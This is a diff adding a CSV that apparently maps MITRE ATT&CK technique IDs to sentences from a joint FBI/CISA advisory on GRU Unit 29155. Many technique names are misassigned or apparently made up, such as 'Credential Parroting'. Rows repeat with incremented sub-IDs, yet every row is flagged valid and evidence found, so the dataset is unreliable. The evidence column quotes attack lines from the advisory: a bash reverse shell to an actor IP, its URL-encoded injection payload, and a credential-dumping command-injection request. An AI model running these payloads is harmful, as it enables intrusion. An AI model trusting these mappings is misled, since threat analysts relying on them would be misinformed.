@@ -1,0 +1,100 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1059.001,Command and Control - Custom Command and Control Protocol,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1059,Command and Control,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056,Process Injection,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.001,Process Injection: DLL Search Order Hijacking,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.002,Process Injection: DLL Side-Loading,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.003,Process Injection: Dynamic-Link Library Injection,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1056.004,Process Injection: Image File Execution Options Injection,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1059.001,Command and Control (C2) Server,Unit 29155 expanded their tradecraft to include offensive cyber operations since at least 2020.,2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1046,Network Service Scanning,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",2,True,True
+T1059.001,Command and Control - Software Component,These individuals appear to be gaining cyber experience and enhancing their technical skills through conducting cyber operations and intrusions.,3,True,True
+T1059,Command and Control,These individuals appear to be gaining cyber experience and enhancing their technical skills through conducting cyber operations and intrusions.,3,True,True
+T1056,Input Capture,"FBI assesses Unit 29155 cyber actors rely on non-GRU actors, including known cyber-criminals and enablers to conduct their operations.",3,True,True
+T1566,Credential Dumping,"FBI assesses Unit 29155 cyber actors rely on non-GRU actors, including known cyber-criminals and enablers to conduct their operations.",3,True,True
+T1053,Spoofing,"FBI assesses Unit 29155 cyber actors rely on non-GRU actors, including known cyber-criminals and enablers to conduct their operations.",3,True,True
+T1041,Command and Control - Custom,"FBI assesses Unit 29155 cyber actors rely on non-GRU actors, including known cyber-criminals and enablers to conduct their operations.",3,True,True
+T1057,Bootkit,"FBI assesses Unit 29155 cyber actors rely on non-GRU actors, including known cyber-criminals and enablers to conduct their operations.",3,True,True
+T1052,Data Encrypted for Impact,"leakage of sensitive information, and systematic sabotage caused by the destruction of data",3,True,True
+T1046,Network Service Scanning,"To date, the FBI has observed more than 14,000 instances of domain scanning across at least 26 NATO members and several additional European Union (EU) countries.",4,True,True
+T1052,Input Validation,Unit 29155 cyber actors have been observed targeting IP ranges used within multiple government and critical infrastructure organizations.,4,True,True
+T1560,Resource Hijacking,Unit 29155 cyber actors have defaced victim websites and used public website domains to post exfiltrated victim information.,4,True,True
+T1530,Unconventional Port,Unit 29155 cyber actors have been observed targeting IP ranges used within multiple government and critical infrastructure organizations.,4,True,True
+T1047,Web Shell,Unit 29155 cyber actors have defaced victim websites and used public website domains to post exfiltrated victim information.,4,True,True
+T1059.001,Network Scanning: Network Scanning,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,5,True,True
+T1057,Network Scanning: Domain Name System (DNS) Resolution,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,5,True,True
+T1057,Network Scanning: Domain Name System (DNS) Resolution,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,5,True,True
+T1057,Network Scanning: Domain Name System (DNS) Resolution,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,5,True,True
+T1059.001,Command and Control: Standard Command and Control Protocol,Adminer in combination with Impacket and ldapdomaindump were tools used for gathering information on AD.,6,True,True
+T1055,Process Injection,"Unit 29155 cyber actors have exploited the following CVEs for initial access , as detailed throughout this advisory:",6,True,True
+T1216,Spearphishing via Service,"The Acunetix vulnerability scanning tool has been used for gathering information on potential vulnerabilities such as blind cross-site scripting, as shown in the following commands:",6,True,True
+T1056,Input Capture,"The Acunetix vulnerability scanning tool has been used for gathering information on potential vulnerabilities such as blind cross-site scripting, as shown in the following commands:",6,True,True
+T1052,Input Validation Error,"The Acunetix vulnerability scanning tool has been used for gathering information on potential vulnerabilities such as blind cross-site scripting, as shown in the following commands:",6,True,True
+T1053,Scheduled Task/Job,"Unit 29155 cyber actors have exploited the following CVEs for initial access , as detailed throughout this advisory:",6,True,True
+T1071.001,Proxy,Unit 29155 cyber actors are known to use VPNs to anonymize their operational activity.,7,True,True
+T1059.001,Command and Control Server Infrastructure,"URL encoded values from txtUser for both commands decoded to embedded bash commands ${@print(system(""bash -i >& /dev/tcp/179.43.175.38/6870 0>&1""))}",8,True,True
+T1059.002,Execution,"POST requests sent to victims with payloads ""txtUser=lol&txtPassword=2&btConnect=Piesl%C4%93gtiesbtConnect=P iesl%C4%93gties&chRemember=on&txtPassword=g00dPa%24%24w0rD&txtUs er=$%7b@print(system(%22bash%20- i%20%3E%26%20%2Fdev%2Ftcp%2F179.43.175.38%2F6870%200%3E%261%22)) %7d""",8,True,True
+T1047,Web Shell,These requests are likely intended to dump configuration settings and credentials : hxxp://<IP>:<port>/PictureCatch.cgi?username=<NAME>&password= %3becho%20%22%3c%21--%23include%20file=%22SYS_CFG%22-- %3e%22%3etmp/Login.htm%3b&data_type=1&attachment=1&channel=1& secret=1&key=PWNED,8,True,True
+T1059.001,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.002,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.003,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.004,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.005,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.006,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.007,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.008,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.009,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.010,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.011,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.012,SMB/Windows Admin Shares,"In one instance, cyber actors used smbclient via ProxyChains to access internal network shares,",9,True,True
+T1059.001,Scheduled Task/Job: Windows,"credentials, while psexec.py was subsequently used to move laterally within a victim network.",10,True,True
+T1210,Exploit Public-Facing Application,Cyber actors used Through the Wire against a victim’s internet-facing Confluence server.,10,True,True
+T1059.001,Command and Control - Software Component,Cyber actors initiated Nmap scans on localized web servers.,11,True,True
+T1059,Command and Control,A reverse shell over HTTPS was used to communicate over listening host on port 8081.,11,True,True
+T1003,OS Credential Dumping,The script secretsdump.py from the Impacket framework was used to obtain domain credentials.,11,True,True
+T1210,Exploit Public-Facing Application,All versions of Confluence Server and Data Center prior to the fixed versions listed by Atlassian are affected by this vulnerability.,11,True,True
+T1204,User Execution: Malware,Cyber actors may have used Raspberry Robin malware in the role of an access broker,11,True,True
+T1110,Brute Force,Cyber actors targeted victims’ Microsoft Outlook Web Access (OWA) infrastructure with password spraying to obtain valid usernames and passwords,11,True,True
+T1059.001,Command and Control Server Infrastructure,which commonly uses a reverse Transmission Control Protocol (TCP) connection to initiate communication with the threat actors’ infrastructure,12,True,True
+T1059.002,Command and Control Server Infrastructure,an established reverse TCP session was observed from victim to actor infrastructure,12,True,True
+T1059.003,Command and Control Server Infrastructure,via the following ports:  1234  1851  43221  443  4444  4688  5432  8080  8081  8082  8084  8085  8088  8089  8090  8443  8487  8888,12,True,True
+T1052,Input Capture,"Use of the Metasploit Framework to search for and/or access modules such as mysql, postgres, and ssh software and features",12,True,True
+T1052,Input Capture,Use of Meterpreter and Netcat to execute reverse shells over ports such as 8081,12,True,True
+T1052,Input Capture,Use of Impacket,12,True,True
+T1052,Input Capture,"Use of PHP (exp_door v1.0.2, b374k, WSO 4.0.5) and the P.A.S. web shells , likely for initial access",12,True,True
+T1190,Exploit Public-Facing Application,"Use of EternalBlue.[16],[17]",12,True,True
+T1210,Exploit Public-Facing Application,Use of reGeorg or Neo-reGeorg to set up a proxy to tunnel network traffic following compromise of a victim website,12,True,True
+T1210,Exploit Public-Facing Application,Use of ProxyChains to run Nmap within,12,True,True
+T1090.003,Proxy with Chain,ProxyChains—a tool used to route internal traffic through a series of proxies —has been used to provide further anonymity and modify system configuration to force Page 9 of 36 | Product ID: AA24-249A FBI | CISA | NSA | et. al TLP:CLEAR TLP:CLEAR network traffic through chains of SOCKS5 proxies and,13,True,True
+T1090.001,Proxy with SOCKS,network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.002,Proxy with SOCKS (Explicit),The following ports used by actor infrastructure include: a. 1080 b. 1333 c. 13381 d. 13391 e. 13666 f. 13871 g. 1448 h. 1888 i. 3130 j. 3140 k. 4337 l. 50001 m. 8079,13,True,True
+T1090.003,Proxy with Chain,network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.002,Proxy with SOCKS (Explicit),network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.001,Proxy with SOCKS,network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.003,Proxy with Chain,network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.002,Proxy with SOCKS (Explicit),network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.001,Proxy with SOCKS,network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.003,Proxy with Chain,network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.002,Proxy with SOCKS (Explicit),network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1090.001,Proxy with SOCKS,network traffic through chains of SOCKS5 proxies and respective ports.,13,True,True
+T1059.001,Command and Control: Standard Command and Control Protocol,PWD=/tmp/.ICE-unix HOME=/ RC_PID=33980 ./java –L rtcp://0.0.0.0:13381/127.0.0.1:13338 -F socks5://{IP Address}:7896,14,True,True
+T1059.002,Command and Control: Data Encrypted/Protected,usr/local/www/apache24 /data/-redacted- /plugins/extension/10ooml a/10oomla.php if (isset($ POST [,14,True,True
+T1059.001,Scheduled Task/Job: Windows,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
+T1059.002,Scheduled Task/Job: Unix,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
+T1059.003,Scheduled Task/Job: Cross-Platform,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
+T1059.005,Scheduled Task/Job: Other,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
+T1059.006,Scheduled Task/Job: Unknown,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
+T1053,Spoofing: Credential Parroting,"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
+T1053.002,Spoofing: Credential Parroting (Remote),"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
+T1053.003,Spoofing: Credential Parroting (Network),"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
+T1053.005,Spoofing: Credential Parroting (Unknown),"Unit 29155 cyber actors have exfiltrated Windows processes and artifacts, such as Local Security Authority Subsystem Service (LSASS) memory dumps",15,True,True
